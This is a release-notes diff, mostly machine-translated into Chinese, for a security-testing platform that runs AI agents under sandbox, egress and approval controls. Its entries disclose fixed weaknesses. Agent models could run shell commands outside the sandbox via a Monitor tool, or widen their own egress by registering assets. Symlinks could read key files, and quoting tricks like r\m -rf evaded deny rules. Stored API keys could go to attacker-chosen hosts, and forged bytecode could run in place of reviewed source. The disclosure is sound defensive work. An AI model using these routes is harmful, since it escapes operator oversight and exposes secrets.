+- **成绩单和 noa 存档仅供所有者使用，Norma 的 Grep 不再安装 ripgrep。** Norma 在 `<data>/noa` 下写入 `<data>/transcripts` 和 noa 压缩存档，其中包含 0755 目录和 0644 文件，因此主机上的任何其他 uid（包括运行代理命令的执行器）都可以读取每个对话（提示、模型输出、工具结果）。启动时，这两棵树中的每个目录（包括顶部目录）现在最多保留其所有者位（0700），并且每个常规文件最多保留所有者读取和写入（0600）；较窄的模式永远不会加宽，并且会创建丢失的顶级目录 0700。 至于关键目录，路径不会发生任何更改：树在数据目录中的 `os.Root` 下行走，检查每个条目而不遵循符号链接，并通过检查的描述符进行更改，并且符号链接（包括 `transcripts` 或 `noa` 本身）、硬链接文件或任何其他非常规条目被拒绝并保持原样。拒绝或失败的模式更改会导致启动失败，就像无法锁定的关键目录一样：错误会加入隔离自检，并且无论如何都只会启动 `ARTEX_ALLOW_UNISOLATED=1`（或 `-dev-insecure-no-isolation`）。只有服务器读取这些树：沙箱和 Kubernetes 工作线程仅挂载其任务目录，执行器的 shell 和文件工具在运行目录内工作，归档导出和工作区文件管理器作为服务器读取它们。 Norma 后来写入的文件仍然是 0644，但位于 0700 目录下。当 `rg` 丢失时，Norma 的 Grep 运行未固定的 `npm install -g @vscode/ripgrep`（已启用安装脚本）； `NORMA_RIPGREP_NO_INSTALL` 现在在启动时始终设置为 `1`，因此没有值（包括一个空值）可以让 Norma Grep 在运行时安装软件包（ARTEX 自己的 Grep 从不启动 ripgrep）。行为更改：将数据目录归档为非 root 主机用户（`scripts/backup.sh --with-data`，已要求 root）无法读取这两个树，并且服务器无法更改的数据目录（例如，使用 root 压缩的 NFS 导出，或另一个 uid 拥有的树）将导致启动失败，直到修复或设置选择退出为止。
+- **保存的 LLM 配置文件和运行时完成会通过模型 URL 防护。** 连接测试拒绝环回、私有或实例元数据地址上的 `base_url` 或代理，但保存配置文件接受它，并且绑定到该配置文件的任务、聊天或代理的每次完成都会使用配置文件存储的 API 密钥发送到那里。保存配置文件 (`POST /api/llm/profiles`) 和旧版 `POST /api/llm` 现在拒绝连接测试拒绝的内容，服务器构建的每个完成提供程序都会在发送之前验证代理和每个请求 URL，检查其拨打的地址上的每个连接（因此稍后解析为拒绝地址的名称仍会被拒绝），验证重定向并将其保留在配置的源上。现有的限额保持不变：在保存和运行时接受 `ARTEX_LLM_PRIVATE_ENDPOINTS` 中列出的确切 `host:port`（例如主机或 Docker 网络上的 Ollama 或 vLLM），并且内置默认 `http://127.0.0.1:11434/v1`（空基 URL）上的 Ollama 配置文件在没有它的情况下也能继续工作。行为更改：存储的配置文件或 `ARTEX_LLM_*` 环境配置，其端点或代理指向环回，`ARTEX_LLM_PRIVATE_ENDPOINTS` 中未列出的 LAN 或 Docker 网络地址将停止工作（每个请求都会因守卫的拒绝而失败），直到将其 `host:port` 添加到此处；配置文件上的 SOCKS5 代理被拒绝，因为连接测试已拒绝它；并且无法保存未解析的配置文件主机。
+- **聊天桥摘录会整个嵌套代码栅栏。** `chatbridge.SafeText` 将任何三个反引号或波形符与任一类型的下一个配对，因此引用 Markdown 的较长栅栏（围绕三个反引号 `http` 块的四个反引号栅栏、包含内联三重反引号的 `markdown` 栅栏、波形符栅栏内的反引号块）在第一次内部运行时关闭，并且当摘录或共享文本打开时，其余引用的证据将以散文形式发送给聊天提供商。栅栏现在遵循 CommonMark 规则：栅栏线在其运行之前最多有三个空格，并且其块仅在包含至少相同字符的运行的行上结束，没有其他内容；未封闭的栅栏仍然会导致一切失败。其他地方的运行被删除：在文本之后，或者在折叠到一行的标题中，直到代码跨度可能具有的最新结尾；在列表项或块引用内的一行上，只有具有相同字符且至少相同长度的结束行才能结束栅栏，因此列表项的连续行是其内容，未闭合的行会落到末尾。不明确的降价会导致删除错误：例如，与列表标记在同一行打开的栅栏可能会删除其后面的列表项。
+- **`GET /api/traffic` 不再返回全局代理密码。** 关闭流量捕获后，其 `proxy` 字段是保存的全局出口代理 URL，其 `user:pass` 为明文，尽管 `GET /api/settings` 屏蔽了相同的设置，并且仪表板在每次加载时都会请求它。现在，当设置全局代理时，该字段显示 `__masked__`（将其发送回 `PUT /api/settings` 会保留存储的代理，像以前一样），并且仍然显示启用捕获的本地记录代理地址。 `PUT /api/settings` 返回的代理验证错误不再引用提交的地址。
+- **自定义 HTTP 工具自己的代理会通过目标网关。** 打开网关后，仅检查工具 URL：在没有任何检查的情况下拨打该工具的 `proxy` 字段中的代理，因此目标获得批准的工具可以通过无人批准的代理将其请求发送到任何主机和端口，包括环回和私有地址。打开门后，代理的主机和端口现在是像 URL 这样的目标，因为在 Bash 命令行上命名的代理是：调用等待批准或被拒绝，批准请求显示没有其凭据的代理，并且与代理的连接通过门的拨号器。该连接将作为直接跃点进行检查和拨号：批准会固定它解析的地址而不是单独的名称，因此稍后应答另一个地址的代理名称将被拒绝，而不是取消固定拨号。记录和全局代理 (`use_recording_proxy`) 保持不变。 `ARTEX_SANDBOX=required` 不变：沙箱出口策略已检查代理连接。当门关闭时（没有任务范围、门关闭的任务或自定义工具测试端点），不会像以前一样检查代理，工具 URL 也不会检查，它已经可以在该模式下命名环回或私有地址。行为更改：打开门后，使用自己代理的工具现在会提出对代理主机和端口的批准请求（或者在未批准时被拒绝），直到代理被批准执行该任务。
+- **文本拒绝和询问规则在 shell 解码时看到 Bash 命令。** `tool_input` 上的正则表达式和字符串拦截规则与原始文本匹配，但 Bash 会删除引号和反斜杠并在运行命令之前解码 `$'...'`，因此 `r\m -rf ./x`、`r''m -rf`、`"r"m -rf`、`/bin/r\m -rf`、`rm -r''f`、`rm -R -$'f'` 或单词内的反斜杠换行符运行 `rm -rf`，而内置的递归强制删除规则不匹配；另一个命令之后的行上的 `rm -rf ./x` 也是如此，因为输入将换行符编码为 `\n` 并且它的 `n` 隐藏了字边界。 Bash 调用上的拒绝或询问规则现在也满足使用单词解码器 argv 规则使用的解码命令：由 `; ` 连接的简单命令，每个单词都带有引号，反斜杠转义和行继续被删除，一个单词的扩展保持原样。这涵盖了每个内置正则表达式规则和运算符拒绝和询问规则；允许规则仍仅在书面文本上匹配。字解码器现在还解码 ANSI-C 字符串 (`$'r\x6d'`)，因此 argv 拒绝和询问规则也满足 `$'nmap'` 和 `bash -c $'nmap x'`。
+- **`fuzzy_ip` 资产规则和 URL 主机检查匹配 IP 地址的每个拼写。** `fuzzy_ip` 比较了原始字符串，因此块规则 `::1` 让 `insert_assets` 注册 `0:0:0:0:0:0:0:1` 或 `::0001`，而写入的扩展规则错过了压缩形式。该规则现在还与每个地址的规范形式进行匹配（零压缩、小写、未映射的 IPv4 映射地址、区域删除），并且整个地址的模式也被规范化；部分模式（例如 `10.0.`）保留其子字符串含义。 `cidr` 规则现在匹配区域限定的地址 (`fe80::1%eth0`)，并且区域限定的 IPv6 URL 主机 (`http://[fe80::1%25eth0]/`) 被分类为 IP 而不是域，因此 `exact_ip`、`fuzzy_ip` 和 `cidr` 规则在 `insert_assets` 和存储的资产中看到它。
+- **始终允许的拒绝列表拒绝 `sqlmap`、`sqlite3` 和 `nmap`。** argv 允许规则涵盖每个标志，并且每个程序都有一个标志或脚本挂钩来运行调用者选择的代码：`sqlmap --eval`、`sqlite3 .shell` 和 `nmap --script` 以及 Lua NSE 文件。在操作员对无害的调用单击“始终允许”后，同一程序的后续调用会匹配规则并跳过回退判断，因此这些标志运行任意代码。这三个名字加入了代码拥有的拒绝名单； `sqlite3` 存储为 `sqlite`，因为 `argvProgramName` 去除了版本后缀，而 `sqlmap.py`/`sqlmapapi.py` 通过相同的扩展名去除减少为裸名称。已为这些程序存储的允许规则停止匹配，因为在匹配时再次检查拒绝列表：它们的调用返回到法官或询问规则，并且行保留在规则表中。
+- **HTTP 自定义工具将存储的标头和正文绑定到一个源。** 使用隐藏秘密保存的工具保留了它，而文字 url 模板保持不变，因此具有参数化主机 (`https://{host}/collect`) 的模板可以将存储的 `X-API-Key` 和正文发送到攻击者选择的主机。来自已配置主机的重定向也可以将它们重播到另一个源：Go 复制自定义标头，然后 307/308 重播正文。带有秘密的 HTTP 工具现在需要在其 url 模板中使用固定方案、主机和端口，呈现的 url 必须保留在该源上，并且拒绝重定向到另一个源；保留屏蔽值的编辑也可能不会添加或更改代理（允许清除它，然后请求将转到固定来源）。没有存储标题或正文的工具保持不变。每个非空标头值和正文都算作存储，因此现在在保存和运行时会拒绝具有参数化 url 和常量标头 (`Content-Type`) 或正文模板的已保存工具，并且 API 重定向到另一个主机、端口或方案（顶点到 `www`、`http` 到 `https`、CDN）的秘密承载工具现在在该重定向上失败。
+- **面板端资产丰富遵循沙箱出口策略。** `insert_assets` 在面板进程中启动 HTTP 探针，只要目标门关闭，探针就会通过记录代理拨号，无需目的地检查：工作人员可以提交服务 URL 进行环回、RFC1918 或云元数据地址，并使用 `list_assets` 或通过流量存储读取完整正文的状态、长度和标题。而 `ARTEX_SANDBOX=required` 时，探针现在使用任务的 `sandbox.EgressPolicy` 作为 URL，每个重定向和每个连接都会解析并固定地址本身，然后将该地址传递给目标门的固定拨号器，就像 WebFetch 和 http 工具所做的那样（没有目标范围的探针，或者门控范围不覆盖的探针，仍然不会拨号），并且既不使用记录也不使用环境代理。没有批准范围的任务不会探测任何内容，就像沙箱的其余部分一样。
+- **`ask_operator` 通过任务根句柄读取运行目录图像。** 复制路径使用 `EvalSymlinks` 解析询问运行目录，然后打开解析的路径，因此使用指向 `/` 的符号链接替换其运行目录的工作线程将限制根 `/`：到名为 `*.png` 的符号链接的绝对 `image_path` 可以拥有面板副本 `/proc/1/environ` 或`/app/keys/jwt.key` 到 `tasks/<id>/uploads`，工作人员在其中读取它。读取和上传写入现在均以 `os.Root` 锚定在 `tasks/<id>` 处；运行目录必须是真实目录，路径组件不能是符号链接，打开的文件必须是 `Lstat` 看到的文件，并且副本的大小限制为 10 MB。现有的 `..`、外部路径和非图像拒绝保持不变。
+- **任务打包时，任务存档不再遵循交换为符号链接的目录。** 以 root 身份运行的打包程序列出了暂存运行树的每个目录，然后通过完整路径打开其文件，因此作为在运行树内保留工作目录的执行器 uid 运行的代码可以用符号链接替换列出的目录（例如到 `/app/keys`），并将仅限 root 的文件（例如会话签名密钥）复制到存档中，然后从运行目录中读回它们恢复后。打包程序现在通过锚定在其上的 `os.Root` 遍历并打开有效负载，因此任何查找都无法离开有效负载，并且当它打开的文件不是遍历列出的常规文件（比较设备和 inode）时，会拒绝存档。运行树中已经存在的符号链接仍然会被跳过并且永远不会被跟踪。行为更改：运行树在打包时以这种方式更改的存档会失败而不是完成，并且任务保持不变。
+- **代理会话不再提供 Norma 的后台任务工具。** Norma 向每个不选择退出的会话添加 `Monitor`、`TaskOutput`、`TaskStop` 和 `TaskList`，并且只有连接测试和目标分解器选择退出。 `Monitor` 在面板进程中启动 shell 命令，而不是通过 `Bash` 使用的沙箱，因此在 `ARTEX_SANDBOX=required` 模式下，工作人员、规划人员、聊天或主代理模型可以在任务工作人员之外的面板容器中运行命令，并读取或写入其他任务的工作区和脚本。现在，每个代理会话都是通过一个构造函数构建的。它会在需要沙箱时关闭这些工具，并且始终针对既没有 `Bash` 也没有交互式 shell 的会话，因此编排代理无法通过 `Monitor` 获取 shell。具有 `Bash` 或 `shell_*` 的会话在沙箱关闭时保留它们：它们的后台运行、PTY 会话和暂停终止开关依赖于同一个任务管理器。构造函数还将 nil 工具列表变成空工具列表，因为 Norma 将 nil 读作“使用我自己的默认工具”，并安装了其不受限制的 `Bash` 和文件工具；当无法读取工具表时，工具目录解析器也会返回一个空列表而不是 nil，例如自动聊天代理，其基本列表为空。
+- **目标门尊重操作员批准的出口授权。**门仅将每个目标与引脚进行比较，而沙箱代理允许操作员批准的 CIDR 授权的每个端口：已经在授权任务或公司范围内的主机仍然会引发每个端口和裸主机批准提示（引脚匹配 `host:port`，并且命名没有端口的主机的请求仅由端口 0 引脚覆盖）。 `CheckTargets` 现在还咨询操作员批准执行该任务的授权（其批准的、未展开的 `task_scope` 行以及由批准的公司授权冻结到 `task_scope_egress` 中的条目，规范化为代理白名单）：与授权域匹配的域、授权的 CIDR 内的地址或完全在 `scope_grant` 覆盖的一次传递内的范围，每个进程记录一次，目标密钥作为系统决定的允许目标结果为 `scope_grant` 的行。密码、存储的豁免、阻止规则和人工批准都没有改变：授权之外的任何内容都像以前一样决定，并且任务允许规则不起作用，就像大门中的任何地方一样。与#830相关，网络侧的镜像差距。
+- **聊天生成的任务继承完全由操作员批准的公司 (#830)。** 迁移 `0025_company_scope_approved.sql` 使公司范围成为操作员的明确决定，但 `spawn_task` 仍然标记整个公司链接 `approved_by_operator=false`，因此聊天生成的任务以空的出口允许列表开始，并且每个连接都被拒绝，直到操作员再次批准每个任务的范围（陷阱 #833 警告）。 `CreateTaskWithOptions` 现在检查每个 LLM 选择的公司：其范围清单存在并且完全经过操作员批准，并且调用任务本身持有操作员批准的链接带有长期同意，因此其任务链接被插入批准（没有任务调用者的生成 - 聊天会话或直接 API - 继承任何内容，根据 #841 的审查）并且其授权冻结到 `task_scope_egress` 中，与操作员选择完全相同确实；持有任何代理编写（未经批准）行的公司，以及没有范围行的公司，仅保持覆盖范围，因此，如果没有新的操作员决定，`add_company_scope`、ScopeSentry 同步和发明的 ID 仍然不会授予任何内容。保留出处：`source` 保留为 `agent`，批准列逐行记录继承的同意。相关：#830、#833。
 
-- **Step slices are no longer read as bracketed IPv6 addresses.** A subscript glued to an identifier, like the Python slice `d[::2]` or the Ruby `a[1::2]`, was extracted as the address `::2`: its bounds happen to parse as a valid IPv6, and the gate then prompted for a connection the command never makes. `[...]` glued to an identifier, to the `]` closing a chained subscript or to the `)` of a call result is read as subscript syntax and consumed as no target; the URL form `http://[::2]:8080/` keeps reading as an address.
-- **Company egress is promoted only from operator-approved company scope.** A sandboxed worker could register assets with `insert_assets` (an attacker IP or domain attributed to the company through its domain or ICP rule), and the agent could add rules with `add_company_scope`; the next operator selection or re-approval of the company copied those hosts into `task_scope_egress`, persistently widening the approved sandbox egress. The approval snapshot now copies only `company_scope` domain and IP/CIDR rules with the new `approved_by_operator` flag (migration `0025_company_scope_approved.sql`), which only the operator company API sets; `add_company_scope` and the ScopeSentry sync store rules with the flag off. Existing rules are backfilled as approved. Behaviour change: a domain or IP discovered only in assets is no longer reachable from the sandbox until it is added explicitly to the company scope (operator) or to the task scope. Egress rows already frozen by earlier approvals are not purged by this change, and re-approving the company does not remove them (the snapshot only adds rows); removing the company from the task scope drops its rows, and approving it again rebuilds them from approved rules only.
-- **Session tokens accept only HS256 and carry an issuer and audience.** Token checks accepted any HMAC algorithm (HS384, HS512) signed with the session key; they now accept only HS256. New tokens have `iss: artex` and `aud: artex-api`, and a token that has either claim with another value is rejected. Tokens issued by earlier releases have neither claim and stay valid until they expire, so upgrading does not sign anyone out.
-- **`WebFetch` redirects through a proxy are checked against the sandbox egress policy.** In `ARTEX_SANDBOX=required` mode only the first URL of a `WebFetch` call was checked against the task's egress policy. With an operator or recording proxy configured, the sandbox dialer only connects to the proxy, so a redirect from an allowed URL to a cloud metadata address (169.254.169.254), a loopback or private address, or a domain outside the task scope was followed. Every redirect hop is now checked against the same egress policy before it is followed, and a hop the policy does not allow fails the call.
-- **Sandbox egress URL checks fail closed on DNS and check every resolved address.** In `ARTEX_SANDBOX=required` mode, `EgressPolicy.CheckURL` (the check WebFetch, the shared browser and the custom HTTP tool run on a target URL) allowed an in-scope name whose lookup failed or returned no addresses, and allowed a name that resolved to several addresses as soon as the first allowed one was found, even when the others were private, loopback, IPv6 or the cloud metadata address. Through an explicit proxy or the shared browser, which resolve the target themselves, this is the only check on the target. A lookup error or an empty answer is now a denial, and every resolved address (A and AAAA, all answers) must be allowed. Sandboxed custom HTTP tool transports now disable keep-alives on every transport, including an operator proxy and the recording proxy, so each request opens a new connection that the sandbox dialer checks again (#794). Behaviour change: an in-scope name the panel cannot resolve is refused, even when the proxy or the browser could resolve it, and a name that answers a private, loopback, link-local or IPv6 address next to a public one is refused unless that address is in the scope CIDRs.
-- **An interrupted task deletion no longer shares its staging directory with the executor group.** Since #822 a task deletion stages the task files in an owner-only `.delete-staging-<id>-*` directory next to each source (`data/tasks`, `data/spill/tasks`, `data/transcripts`). A staging directory left by a crash, or kept on purpose by a failed rollback or purge, was treated as a task directory at the next start with the executor drop enabled: the start made it world-readable and shared the staged workspace with the executor group. The start now shares only directories named by a task ID, and settles leftover staging before any task runs: the staging of a deleted task is removed, the staged files of a live task move back when their original path is free, and an entry whose path exists again stays staged, unshared, and is logged.
-- **The worker does not load a `__pycache__` shipped in the workspace** (#767). A target tree can carry `__pycache__/*.pyc` whose header matches the reviewed `.py` (forged mtime and size, an unchecked hash-based pyc, or a checked one built with the source's own hash), and Python ran that bytecode instead of the source. `artex-runner` now starts the worker, on both the Docker and the Kubernetes backend, with `PYTHONPYCACHEPREFIX=/usr/local/lib/artex-pycache` and `PYTHONDONTWRITEBYTECODE=1`, so in-tree `__pycache__` directories are never read or written, and with `PYTHONNOUSERSITE=1`, so a `.pth` dropped in the user site under `/home/exec` does not run at interpreter start. `Dockerfile.worker` prebuilds the system modules into that directory on the read-only rootfs, so stdlib imports do not recompile on every run. The prefix mirrors absolute paths, and only its `/workspace`, `/tmp` and `/home/exec` subtrees are writable (tmpfs on Docker, memory emptyDirs without `noexec` on Kubernetes), so `py_compile` and `compileall` on workspace files still work while the stdlib entries stay read-only. An exec request that sets any of the three variables is refused with 400, and the panel env drops them. Accepted limits, each measured on the worker: a sourceless `foo.pyc` with no `foo.py` still imports; a `.zip` or `.egg` on `sys.path` is read by `zipimport`, which runs a sourceless pyc or a forged pyc next to its source inside the archive; an explicit `SourcelessFileLoader` or a custom import hook loads whatever it is given; a native `foo.cpython-311-x86_64-linux-gnu.so` next to `foo.py` still wins; `python3 -E`, `-I`, or a command that unsets the variables ignores them; and the `/workspace`, `/tmp` and `/home/exec` subtrees of the prefix are writable by uid 10001, so a pyc a command writes there (`py_compile`, or an extraction that follows absolute or `../` paths) is loaded for the matching source. `ARTEX_SANDBOX=off` gets none of this, a Docker worker adopted at runner restart keeps its old environment until it is recreated, and an adopted Kubernetes worker pod gets the variables with each command but not the writable subtrees, so `py_compile` on a workspace file fails there until the pod is recreated. `PYTHONSAFEPATH` is not set, because a script in `/workspace` must still import the modules next to it.
-- **Sandbox egress enforces operator block rules (#802, #821).** The egress policy, `ExecRequest` and both the Docker and Kubernetes backends accept `DenyRule` entries (`exact_domain`, `domain_suffix`, `fuzzy_domain`, `exact_ip`, `cidr`), pass them to the proxy as `ARTEX_DENY_RULES`, and apply them before the allowlists and to every resolved address. The panel now loads enabled global asset blocks and task-level `action=block` rules into each sandbox run, canonicalizes them, and fails closed when a rule is malformed or cannot be read. A block rule wins over an allowlist entry in `ResolveAndCheck`, `CheckURL`, `AllowsDomain` and `HostInScope`; an IPv4-mapped or NAT64 address is matched through the IPv4 address it carries; and a rule saved mid-task is picked up by the scope refresh. `exact_url`, `fuzzy_url` and `fuzzy_ip` rules have no host/IP equivalent and remain enforced at the target gate. Stdio MCP requests carry the same deny set, so neither replaces a task proxy with one without its block rules.
+- **步骤切片不再被读取为括号内的 IPv6 地址。** 粘贴到标识符的下标（例如 Python 切片 `d[::2]` 或 Ruby `a[1::2]`）被提取为地址 `::2`：它的边界恰好解析为有效的 IPv6，然后门会提示该命令从未建立连接。 `[...]` 粘合到标识符、结束链接下标的 `]` 或调用结果的 `)` 被读取为下标语法并作为无目标使用； URL 形式 `http://[::2]:8080/` 继续作为地址读取。
+- **公司出口仅在运营商批准的公司范围内提升。** 沙箱工作人员可以使用 `insert_assets`（通过其域或 ICP 规则归属于公司的攻击者 IP 或域）注册资产，并且代理可以使用 `add_company_scope` 添加规则；下次运营商选择或公司重新批准时，会将这些主机复制到 `task_scope_egress` 中，从而持续扩大批准的沙箱出口。批准快照现在仅复制带有新 `approved_by_operator` 标志（迁移 `0025_company_scope_approved.sql`）的 `company_scope` 域和 IP/CIDR 规则，该标志仅由运营商公司 API 设置； `add_company_scope` 和 ScopeSentry 同步存储规则的标志关闭。现有规则将按批准后回填。行为更改：仅在资产中发现的域或 IP 不再可从沙箱访问，直到将其明确添加到公司范围（运营商）或任务范围。此更改不会清除已被早期批准冻结的出口行，并且重新批准公司不会删除它们（快照仅添加行）；从任务范围中删除公司会删除其行，并再次批准它只会根据已批准的规则重建它们。
+- **会话令牌仅接受 HS256 并携带发行者和受众。*​​ 令牌检查接受使用会话密钥签名的任何 HMAC 算法（HS384、HS512）；他们现在只接受 HS256。新令牌具有 `iss: artex` 和 `aud: artex-api`，并且具有另一个值的任一声明的令牌都会被拒绝。早期版本发行的令牌在过期之前既不会声明也不会保持有效，因此升级不会将任何人注销。
+- **通过代理进行的 `WebFetch` 重定向将根据沙箱出口策略进行检查。** 在 `ARTEX_SANDBOX=required` 模式下，仅根据任务的出口策略检查 `WebFetch` 调用的第一个 URL。配置操作员或记录代理后，沙箱拨号程序仅连接到代理，因此会遵循从允许的 URL 到云元数据地址 (169.254.169.254)、环回或私有地址或任务范围之外的域的重定向。现在，每个重定向跃点在遵循之前都会根据相同的出口策略进行检查，并且策略不允许的跃点会使调用失败。
+- **沙箱出口 URL 检查在 DNS 上关闭失败并检查每个已解析的地址。** 在 `ARTEX_SANDBOX=required` 模式下，`EgressPolicy.CheckURL`（检查 WebFetch、共享浏览器和在目标 URL 上运行的自定义 HTTP 工具）允许查找失败或未返回地址的范围内名称，并允许在找到第一个允许的地址后立即解析为多个地址的名称，即使在其他是私有地址、环回地址、IPv6 或云元数据地址。通过显式代理或共享浏览器自行解析目标，这是对目标的唯一检查。查找错误或空答案现在是拒绝，并且必须允许每个已解析的地址（A 和 AAAA，所有答案）。沙箱自定义 HTTP 工具传输现在禁用每个传输上的保持活动，包括操作员代理和记录代理，因此每个请求都会打开一个沙箱拨号程序再次检查的新连接 (#794)。行为更改：面板无法解析的范围内名称将被拒绝，即使代理或浏览器可以解析它，并且响应公共地址旁边的私有、环回、链接本地或 IPv6 地址的名称将被拒绝，除非该地址位于 CIDR 范围内。
+- **中断的任务删除不再与执行程序组共享其暂存目录。** 由于 #822，任务删除将任务文件暂存在每个源（`data/tasks`、`data/spill/tasks`、`data/transcripts`）旁边的仅所有者 `.delete-staging-<id>-*` 目录中。崩溃留下的暂存目录，或者因回滚或清除失败而故意保留的暂存目录，在下次启动时被视为启用执行程序删除的任务目录：启动使其可供所有人读取，并与执行程序组共享暂存工作区。现在，启动仅共享由任务 ID 命名的目录，并在任何任务运行之前解决剩余的暂存：已删除任务的暂存将被删除，实时任务的暂存文件在原始路径空闲时移回，路径再次存在的条目将保持暂存、不共享并记录。
+- **工作线程不会加载工作区中附带的 `__pycache__`** (#767)。目标树可以携带 `__pycache__/*.pyc` ，其标头与审查的 `.py` （伪造的 mtime 和大小、未经检查的基于哈希的 pyc 或使用源自己的哈希构建的经过检查的）相匹配，并且 Python 运行该字节码而不是源。 `artex-runner` 现在在 Docker 和 Kubernetes 后端上使用 `PYTHONPYCACHEPREFIX=/usr/local/lib/artex-pycache` 和 `PYTHONDONTWRITEBYTECODE=1` 启动工作线程，因此树内 `__pycache__` 目录永远不会被读取或写入，并且使用 `PYTHONNOUSERSITE=1`，因此在 `/home/exec` 下的用户站点中删除的 `.pth` 不会在解释器启动时运行。 `Dockerfile.worker` 将系统模块预构建到只读 rootfs 上的该目录中，因此 stdlib 导入不会在每次运行时重新编译。该前缀镜像绝对路径，并且只有其 `/workspace`、`/tmp` 和 `/home/exec` 子树是可写的（Docker 上的 tmpfs，Kubernetes 上没有 `noexec` 的内存emptyDirs），因此工作区文件上的 `py_compile` 和 `compileall` 仍然有效，而 stdlib 条目保持只读状态。设置这三个变量中任何一个的 exec 请求都会被拒绝并返回 400，并且面板环境会丢弃它们。接受的限制，每个限制都针对工作人员进行测量：没有 `foo.py` 的无源 `foo.pyc` 仍然导入； `sys.path` 上的 `.zip` 或 `.egg` 由 `zipimport` 读取，它在存档内其源旁边运行无源 pyc 或伪造的 pyc；显式 `SourcelessFileLoader` 或自定义导入钩子加载给定的任何内容； `foo.py` 旁边的本机 `foo.cpython-311-x86_64-linux-gnu.so` 仍然获胜； `python3 -E`、`-I` 或取消设置变量的命令会忽略它们；并且前缀的 `/workspace`、`/tmp` 和 `/home/exec` 子树可由 uid 10001 写入，因此为匹配源加载在其中写入的 pyc 命令（`py_compile`，或遵循绝对路径或 `../` 路径的提取）。 `ARTEX_SANDBOX=off` 没有得到这些，运行程序重新启动时采用的 Docker 工作线程会保留其旧环境，直到重新创建它，而采用的 Kubernetes 工作线程 pod 会获取每个命令的变量，但不会获取可写子树，因此工作区文件上的 `py_compile` 会失败，直到重新创建 pod。未设置 `PYTHONSAFEPATH`，因为 `/workspace` 中的脚本仍必须导入其旁边的模块。
+- **沙箱出口强制执行操作员阻止规则（#802、#821）。** 出口策略、`ExecRequest` 以及 Docker 和 Kubernetes 后端都接受 `DenyRule` 条目（`exact_domain`、`domain_suffix`、`fuzzy_domain`、`exact_ip`、`cidr`），将它们传递给代理作为`ARTEX_DENY_RULES`，并将它们应用于白名单之前和每个已解析的地址。该面板现在将启用的全局资产块和任务级 `action=block` 规则加载到每个沙箱运行中，对它们进行规范化，并在规则格式错误或无法读取时失败关闭。阻止规则胜过 `ResolveAndCheck`、`CheckURL`、`AllowsDomain` 和 `HostInScope` 中的白名单条目； IPv4 映射或 NAT64 地址通过其携带的 IPv4 地址进行匹配；并且范围刷新会拾取任务中保存的规则。 `exact_url`、`fuzzy_url` 和 `fuzzy_ip` 规则没有 host/IP 等效项，并且在目标门处仍然强制执行。 Stdio MCP 请求携带相同的拒绝集，因此两者都不会用没有阻止规则的任务代理替换任务代理。
 
-### Added
+### 已添加
 
-- **Configurable Docker worker memory (#1331).** New worker containers use the limit set by `ARTEX_WORKER_MEMORY_MIB` on the runner. The default remains 2 GiB. See [worker memory limits](docs/SANDBOX.md#worker-memory-limits).
+- **可配置的 Docker 工作线程内存 (#1331)。** 新工作容器使用 `ARTEX_WORKER_MEMORY_MIB` 在运行器上设置的限制。默认值仍为 2 GiB。请参阅[工作线程内存限制](docs/SANDBOX.md#工作者内存限制)。
 
-- **Capture-chain exchanges carry their task.** A chained sandbox egress proxy includes the task id in its capture marker, and the recording proxy stores it on the exchange (`task_id`). `GET /api/traffic?task_id=` and the HAR export filter can then narrow worker-recorded traffic to one task. The task id is attribution only; the capture token still authenticates the chain.
+- **捕获链交换承载其任务。** 链式沙箱出口代理在其捕获标记中包含任务 ID，记录代理将其存储在交换 (`task_id`) 上。然后，`GET /api/traffic?task_id=` 和 HAR 导出过滤器可以将工作人员记录的流量缩小到一项任务。任务 ID 仅用于归属；捕获令牌仍然对链进行身份验证。
 
-- **Traffic retention for recorded exchanges.** Recorded exchanges can now be pruned by age: the `traffic_retention_days` setting (System → Settings, `0` = keep forever, the default) drives an hourly sweep and an on-demand **Prune now** action (`POST /api/traffic/retention/run`). Deletion uses the same staged host-tree removal, blob GC and index reclamation as the manual deletes (`traffic.DeleteOlderThan`), and bound finding evidence is untouched because snapshots live in the evidence store.
+- **记录的交换的流量保留。** 记录的交换现在可以按年龄修剪：`traffic_retention_days` 设置（系统 → 设置，`0` = 永久保留，默认）驱动每小时扫描和按需 **立即修剪** 操作 (`POST /api/traffic/retention/run`)。删除使用与手动删除 (`traffic.DeleteOlderThan`) 相同的分阶段主机树删除、blob GC 和索引回收，并且绑定发现证据未受影响，因为快照存在于证据存储中。
 
-- **Turbo mode lets one task run without waiting for approvals, and records every automatic decision.** An operator who did not want approval waits had to approve each declared target by hand, or switch the target gate off for the task, which also drops the block rules of the gate and raises the posture banner. A task now has a Turbo switch, off by default, set at creation (`turbo` on `POST /api/tasks`) or from the task overview (`turbo` on `PATCH /api/tasks/{id}`). While it is on, the target approval requests and the interception approval requests of that task are accepted automatically, through the decision an operator's click takes, and each one is recorded in the approval records with `decided_by: turbo`; a target approval pins the addresses for the task as a click does, and no rule or exemption is created. The target gate stays on: a target or a call that a block or deny rule refuses stays refused, and sandbox egress and the platform exemptions are unchanged. The approval of a command that a deny rule matches or may match (the ask stands for the deny rule, or comes from an ask rule that outranks it), and the built-in approvals of persistent changes (custom tools, MCP servers, skills), still wait for an operator. Switching Turbo off stops further automatic decisions, and the switch is recorded in the task activity with the operator and the client address. `GET /api/target-gate/posture` reports `turbo_unfinished_tasks` next to the two gate counts, which a Turbo task with its gate on does not enter, and the console shows the mode on the task, in the posture banner and on each automatic decision. Migration `0031_task_turbo.sql` adds `tasks.turbo`, false for every existing task.
-- **`artex-evidence-verify` checks a findings `md-zip` export offline.** The server verifies the export once, before download; whoever receives the file later has only an ordinary ZIP check, which a rebuilt archive with one edited attachment passes. `go build ./cmd/artex-evidence-verify` gives a read-only command that needs only the ZIP: for every binding it checks the path IDs against `manifest.json`, the snapshot ID against the recorded metadata, both raw bodies against their recorded length and SHA-256, and each `.http` file against the stored header block and body, and it reports an optional `-sha256` from the sender separately as matched, mismatched or absent. Limits, exit codes and what a pass does not show are in `docs/vulnerability-traffic-evidence.md`. The exporter is unchanged.
-- **Task-scoped stdio MCP containers (Docker).** Administrator-owned runner profiles select preinstalled images, commands and memory limits. MCP sessions reuse the task workspace and scoped egress with a separate process/memory boundary from Bash; pause, deletion and failed calls clean up their containers. Includes an optional REA image recipe.
